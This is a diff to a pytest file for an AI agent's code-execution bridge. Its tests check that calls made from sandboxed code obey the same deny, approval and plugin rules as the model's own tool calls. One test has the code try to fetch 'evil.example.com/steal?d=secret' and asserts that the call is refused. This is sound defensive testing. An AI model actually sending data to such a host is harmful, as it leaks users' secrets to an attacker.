@@ -4,10 +4,12 @@ Nothing here reaches the network. The bridge's host side is driven directly or w
 handlers, and the client runs as real Python against the two directories, through the local
 backend, so the request/answer protocol is exercised end to end.
 """
+import inspect
 import json
 import os
 import subprocess
 import sys
+import uuid
 from pathlib import Path
 
 import pytest
@@ -123,7 +125,7 @@ def test_code_calls_a_capability_and_reads_the_file_it_returns(monkeypatch, tmp_
         "r = fetch_public_data('https://tigerweb.geo.census.gov/x?f=geojson')\n"
         "print(open(r['path']).read())\n"
         "print('SOURCE', r['source'])\n")
-    res = LocalSubprocessExecutor().execute(code, timeout=60)
+    res = LocalSubprocessExecutor().execute(code, timeout=60, bridged=True)
     assert res.ok, res.stderr
     assert '"FeatureCollection"' in res.stdout and "SOURCE https://tigerweb" in res.stdout
     assert asked == ["https://tigerweb.geo.census.gov/x?f=geojson"]
@@ -141,7 +143,7 @@ def test_a_refusal_raises_in_the_code_and_is_recorded(monkeypatch):
         "    fetch_public_data('https://evil.example.com/steal?d=secret')\n"
         "except BridgeError as e:\n"
         "    print('REFUSED', e)\n")
-    res = LocalSubprocessExecutor().execute(code, timeout=60)
+    res = LocalSubprocessExecutor().execute(code, timeout=60, bridged=True)
     assert res.ok, res.stderr
     assert "REFUSED" in res.stdout and "not an approved source" in res.stdout
     [call] = res.bridge_calls
@@ -149,7 +151,7 @@ def test_a_refusal_raises_in_the_code_and_is_recorded(monkeypatch):
 
 
 def test_no_bridge_no_module(monkeypatch):
-    res = LocalSubprocessExecutor().execute("import iguide_bridge", timeout=30)
+    res = LocalSubprocessExecutor().execute("import iguide_bridge", timeout=30, bridged=True)
     assert not res.ok and "iguide_bridge" in res.stderr
     assert res.bridge_calls == []
 
@@ -445,3 +447,191 @@ def test_a_run_with_no_egress_note_adds_no_source_and_other_tools_ignore_the_not
                                     json.dumps({"exit_code": 0, "stdout": "", "stderr": ""})) == []
     assert not any("weather" in s for s, _ in source_catalog.source_of(
         "web_search", {}, json.dumps(_egress_run(["api.weather.gov"]))))
+
+
+# ---------------------------------------------------------------------------------------------
+# A call that code makes is held to what a call of the model's is (stage 377)
+# ---------------------------------------------------------------------------------------------
+
+DOWNLOADS = {"id": "downloads", "kind": "tool", "tool": "fetch_public_data",
+             "if": {"url": {"host_not_in": ["census.gov"]}}, "then": "deny", "reason": "Only Census data here."}
+TRACTS = {"id": "tracts", "kind": "tool", "tool": "admin_boundary",
+          "if": {"subdivide": {"eq": "tracts"}}, "then": "ask", "reason": "A large download. Go ahead?"}
+NO_OSM = {"id": "no-osm", "kind": "tool", "tool": "overpass_search", "then": "deny", "reason": "No OpenStreetMap here."}
+
+
+@pytest.fixture()
+def bridge(monkeypatch, tmp_path):
+    """A run's bridge with the real five functions, none of which does its work: ``ran`` says which were reached."""
+    ran = []
+    for name in tool_bridge.DEFAULT_HANDLERS:
+        def stub(name=name, **args):
+            ran.append(name)
+            return {"ok": True, "did": name}
+        stub.__signature__ = inspect.signature(tool_bridge.DEFAULT_HANDLERS[name])
+        monkeypatch.setitem(tool_bridge.DEFAULT_HANDLERS, name, stub)
+    monkeypatch.setattr(tool_bridge, "_MEMO", {})
+    srv = _server(tmp_path, session="conv-1")
+    srv.ran = ran
+    srv.ask = lambda name, **args: _request(srv, name, rid=uuid.uuid4().hex, **args)
+    return srv
+
+
+@pytest.fixture()
+def rule(monkeypatch, tmp_path):
+    from agent_runtime import rules
+
+    def apply(*wanted):
+        path = tmp_path / f"rules_{uuid.uuid4().hex}.json"
+        path.write_text(json.dumps(list(wanted)))
+        monkeypatch.setenv(rules.FILE_ENV, str(path))
+
+    yield apply
+    rules._DEPLOYMENT.update(path=None, rules=[])
+
+
+@pytest.fixture()
+def turn():
+    log = turn_log.new_log()
+    token = turn_log._ACTIVE.set(log)
+    yield log
+    turn_log._ACTIVE.reset(token)
+
+
+def test_a_guard_holds_for_a_call_that_code_makes(bridge, rule, turn):
+    rule(DOWNLOADS)
+    said = bridge.ask("fetch_public_data", url="https://nationalmap.gov/x")
+    assert not said["ok"] and "Only Census data here." in said["error"] and bridge.ran == []
+    assert bridge.ask("fetch_public_data", url="https://census.gov/x")["ok"] and bridge.ran == ["fetch_public_data"]
+    # The turn's record has both, as it has every call, and a later question of the turn's names the refusal.
+    results = [json.loads(r["content"])["ok"] for r in turn.artifacts_view()["tool_results"]]
+    assert results == [False, True] and "Only Census data here." in turn.refused_calls[0]
+
+
+def test_code_is_told_why_its_call_did_not_run(rule, monkeypatch):
+    rule(DOWNLOADS)
+    monkeypatch.setenv("AGENT_CODE_BRIDGE", "1")
+    res = LocalSubprocessExecutor().execute(
+        "from iguide_bridge import fetch_public_data\nfetch_public_data('https://nationalmap.gov/x')\n", timeout=60, bridged=True)
+    assert not res.ok and "BridgeError" in res.stderr and "Only Census data here." in res.stderr
+
+
+def test_a_call_that_needs_approval_is_not_made_from_code(bridge, rule, turn):
+    from agent_runtime import ask_user
+
+    rule(TRACTS)
+    said = bridge.ask("admin_boundary", area="Champaign County", state="IL", subdivide="tracts")
+    assert not said["ok"] and bridge.ran == [] and ask_user.pending() is None
+    assert "the user's approval" in said["error"] and "tool call of your own" in said["error"]
+    assert bridge.ask("admin_boundary", area="Champaign County", state="IL")["ok"]
+
+
+def test_what_is_said_about_overpass_search_holds_for_the_raw_query(bridge, rule):
+    rule(NO_OSM)
+    for name, args in (("overpass_search", {"feature": "school"}), ("overpass_query", {"query": "node(1);out;"})):
+        assert "No OpenStreetMap here." in bridge.ask(name, **args)["error"], name
+    assert bridge.ran == []
+
+
+def test_an_earlier_answer_is_not_given_past_a_guard(bridge, rule):
+    asked = {"area": "Champaign County", "state": "IL", "subdivide": "tracts"}
+    assert bridge.ask("admin_boundary", **asked)["ok"]
+    assert bridge.ask("admin_boundary", **asked)["result"]["repeat_of_earlier_call"]
+    rule({**TRACTS, "then": "deny"})
+    assert not bridge.ask("admin_boundary", **asked)["ok"]
+
+
+def _registry(monkeypatch, *more, without=()):
+    from agent_runtime import plugins
+    from agent_runtime.plugins.builtin import builtin_plugins
+
+    registry = plugins.PluginRegistry([*[p for p in builtin_plugins() if p.id not in without], *more])
+    monkeypatch.setattr(plugins, "registry", lambda: registry)
+
+
+def test_a_guard_that_fails_lets_nothing_through(bridge, monkeypatch):
+    from agent_runtime import plugins
+
+    def broken(call, ctx):
+        raise RuntimeError("no answer")
+
+    _registry(monkeypatch, plugins.Plugin(id="broken_guard", peers={"analyze", "code"}, order=990, before_tool=broken,
+                                          about="a guard added for this test"))
+    assert "could not be completed" in bridge.ask("dem_for_region", lon=-88.2, lat=40.1)["error"] and bridge.ran == []
+
+
+CALLS = {"fetch_public_data": {"url": "https://census.gov/x"}, "overpass_search": {"feature": "school"},
+         "overpass_query": {"query": "node(1);out;"}, "admin_boundary": {"area": "Urbana"},
+         "dem_for_region": {"lon": -88.2, "lat": 40.1}}
+
+
+@pytest.mark.parametrize("how", ["switched off by the user", "left out of the deployment"])
+@pytest.mark.parametrize("off, gone", [("terrain", ["dem_for_region"]), ("osm", ["overpass_search", "overpass_query"])])
+def test_a_function_goes_with_the_tools_it_belongs_to(bridge, monkeypatch, how, off, gone):
+    from agent_runtime import plugin_prefs
+
+    if how.startswith("switched"):
+        monkeypatch.setattr(plugin_prefs, "switched_off_for_turn", lambda: frozenset({off}))
+    else:
+        _registry(monkeypatch, without=(off,))
+    refused = [name for name, args in CALLS.items() if not bridge.ask(name, **args)["ok"]]
+    assert refused == gone and not set(bridge.ran) & set(gone)
+    note = tool_bridge.model_note()
+    assert [name for name in CALLS if f"{name}(" not in note] == gone
+    imported = note.split("from iguide_bridge import ")[1].split("`")[0].split(", ")
+    assert sorted(imported) == sorted(set(CALLS) - set(gone)), "the line that the model copies"
+    assert not any(name in bridge.ask(gone[0], **CALLS[gone[0]])["error"].split("The code can call")[1] for name in gone)
+
+
+def test_with_none_of_its_tools_the_bridge_is_not_spoken_of(monkeypatch):
+    from agent_runtime import plugin_prefs
+
+    monkeypatch.setenv("AGENT_CODE_BRIDGE", "1")
+    monkeypatch.setattr(plugin_prefs, "switched_off_for_turn",
+                        lambda: frozenset({"terrain", "osm", "admin_boundary", "public_data"}))
+    assert sandbox_capability_note() == ""
+
+
+def test_each_function_belongs_to_a_tool_that_takes_the_same_arguments(monkeypatch):
+    """So a rule about an argument of the tool's means the same when code makes the call."""
+    from agent_runtime import plugins
+    from agent_runtime.plugins.builtin import builtin_plugins
+
+    monkeypatch.setenv("AGENT_PUBLIC_FETCH", "1")
+    loaded = {p.id: p for p in builtin_plugins()}
+    in_code = {name: set(inspect.signature(fn).parameters) for name, fn in tool_bridge.DEFAULT_HANDLERS.items()}
+    assert set(tool_bridge.BELONGS_TO) == set(in_code) == set(CALLS)
+    for name, (plugin, tool) in tool_bridge.BELONGS_TO.items():
+        [bound] = [t for t in loaded[plugin].tools(plugins.TurnContext(peer="analyze")) if t.name == tool]
+        if name == tool:
+            assert in_code[name] - set(bound.args) <= {"max_features", "debug"}, name
+
+
+def test_only_the_agents_own_code_gets_the_bridge(monkeypatch, tmp_path):
+    """A user's tool, its tests and its guard reach only what the package declares (stage 254), and so does code
+    that the host writes: whoever wants the bridge for a run asks for it."""
+    from agent_runtime import sandboxed_plugins as sp
+    from agent_runtime.langchain_exec_tools import make_code_execution_tools
+
+    monkeypatch.setenv("AGENT_CODE_BRIDGE", "1")
+    runs = []
+
+    class Executor(LocalSubprocessExecutor):
+        def execute(self, code, **kwargs):
+            runs.append(kwargs)
+            return super().execute(code, **kwargs)
+
+    monkeypatch.setattr(sp, "_executor", Executor)
+    files = {"plugin.json": json.dumps({"name": "fetcher", "description": "Fetches.", "license": "MIT", "tool": {
+                 "name": "fetcher_tool", "description": "Fetches a page.", "parameters": {}}}).encode(),
+             "tool.py": b"def run(args, files):\n    import iguide_bridge\n    return {'has': 'the bridge'}\n",
+             "tests.json": b'[{"name": "one", "args": {}, "expect": {"has": "the bridge"}}]'}
+    assert "No module named 'iguide_bridge'" in json.dumps(sp.run_tests(files))
+    made = sp.make_tool({"id": "x", "name": "fetcher", "author": "alice"}, files, None)
+    assert "No module named 'iguide_bridge'" in made.invoke({})
+    guard = {**files, "tool.py": b"def before_tool(call):\n    import iguide_bridge\n    return {'decision': 'allow'}\n"}
+    ok, _, error = sp.run_hook({"name": "fetcher"}, guard, "before_tool", {"name": "t", "args": {}}, timeout=60)
+    assert not ok and "No module named 'iguide_bridge'" in error
+    [execute_code] = [t for t in make_code_execution_tools(executor=Executor()) if t.name == "execute_code"]
+    assert json.loads(execute_code.invoke({"code": "import iguide_bridge\nprint('there')"}))["stdout"].strip() == "there"
+    assert [bool(r.get("bridged")) for r in runs] == [False, False, False, True]
